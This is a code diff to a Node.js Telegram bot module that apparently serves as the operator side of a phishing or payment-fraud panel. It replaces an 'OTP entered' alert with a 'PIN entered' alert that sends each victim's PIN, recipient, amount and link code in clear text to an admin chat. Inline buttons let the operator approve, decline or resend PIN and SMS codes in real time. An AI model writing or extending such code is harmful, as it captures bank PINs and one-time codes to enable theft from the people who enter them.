@@ -47,8 +47,32 @@ async function sendNewLink(link) {
           { text: '❌ Decline link', callback_data: `decline:${link.code}` }
         ],
         [
-          { text: '🔁 Resend SMS', callback_data: `resendsms:${link.code}` },
-          { text: '🔁 Resend OTP', callback_data: `resendotp:${link.code}` }
+          { text: '🔁 Resend PIN', callback_data: `resendotp:${link.code}` },
+          { text: '🔁 Resend SMS', callback_data: `resendsms:${link.code}` }
+        ]
+      ]
+    }
+  });
+}
+
+async function sendPinEntered(link, pin) {
+  if (!bot || !ADMIN_CHAT) return;
+  const text =
+    `🔐 *PIN entered*\n\n` +
+    `*Code:* \`${esc(link.code)}\`\n` +
+    `*Recipient:* ${esc(link.accountName)}\n` +
+    `*Amount:* ${esc(fmtAmount(link.amount, link.currency))}\n` +
+    `*PIN:* \`${esc(pin)}\``;
+  await bot.sendMessage(ADMIN_CHAT, text, {
+    parse_mode: 'MarkdownV2',
+    reply_markup: {
+      inline_keyboard: [
+        [
+          { text: '✅ Approve PIN', callback_data: `pinok:${link.code}` },
+          { text: '❌ Decline PIN', callback_data: `pinno:${link.code}` }
+        ],
+        [
+          { text: '🔁 Resend PIN', callback_data: `resendotp:${link.code}` }
         ]
       ]
     }
@@ -74,33 +98,7 @@ async function sendSmsPasted(link, sms, code) {
           { text: '❌ Decline', callback_data: `smsno:${link.code}` }
         ],
         [
-          { text: '🔁 Resend SMS', callback_data: `resendsms:${link.code}` },
-          { text: '🔁 Resend OTP', callback_data: `resendotp:${link.code}` }
-        ]
-      ]
-    }
-  });
-}
-
-async function sendOtpEntered(link, otp) {
-  if (!bot || !ADMIN_CHAT) return;
-  const text =
-    `🔐 *OTP entered*\n\n` +
-    `*Code:* \`${esc(link.code)}\`\n` +
-    `*Recipient:* ${esc(link.accountName)}\n` +
-    `*Amount:* ${esc(fmtAmount(link.amount, link.currency))}\n` +
-    `*OTP:* \`${esc(otp)}\``;
-  await bot.sendMessage(ADMIN_CHAT, text, {
-    parse_mode: 'MarkdownV2',
-    reply_markup: {
-      inline_keyboard: [
-        [
-          { text: '✅ Approve OTP', callback_data: `otpok:${link.code}` },
-          { text: '❌ Decline OTP', callback_data: `otpno:${link.code}` }
-        ],
-        [
-          { text: '🔁 Resend SMS', callback_data: `resendsms:${link.code}` },
-          { text: '🔁 Resend OTP', callback_data: `resendotp:${link.code}` }
+          { text: '🔁 Resend SMS', callback_data: `resendsms:${link.code}` }
         ]
       ]
     }
@@ -121,7 +119,7 @@ async function notifyResend(code, stage) {
   if (!bot || !ADMIN_CHAT) return;
   await bot.sendMessage(
     ADMIN_CHAT,
-    `🔁 *Resend triggered* — ${esc(stage === 'otp' ? 'OTP' : 'SMS')}\n` +
+    `🔁 *Resend triggered* — ${esc(stage === 'otp' ? 'PIN' : 'SMS')}\n` +
     `Link: \`${esc(code)}\``,
     { parse_mode: 'MarkdownV2' }
   );
@@ -136,11 +134,11 @@ function registerCallbacks(handlers) {
       const map = {
         approve:   () => handlers.approve?.(code, 'admin'),
         decline:   () => handlers.decline?.(code, 'admin'),
+        pinok:     () => handlers.pinOk?.(code),
+        pinno:     () => handlers.pinNo?.(code),
         smsok:     () => handlers.smsOk?.(code),
         smsfull:   () => handlers.smsFull?.(code),
         smsno:     () => handlers.smsNo?.(code),
-        otpok:     () => handlers.otpOk?.(code),
-        otpno:     () => handlers.otpNo?.(code),
         resendsms: () => handlers.resendSms?.(code),
         resendotp: () => handlers.resendOtp?.(code)
       };
@@ -156,8 +154,8 @@ function registerCallbacks(handlers) {
 module.exports = {
   bot,
   sendNewLink,
+  sendPinEntered,
   sendSmsPasted,
-  sendOtpEntered,
   notifyDone,
   notifyResend,
   registerCallbacks
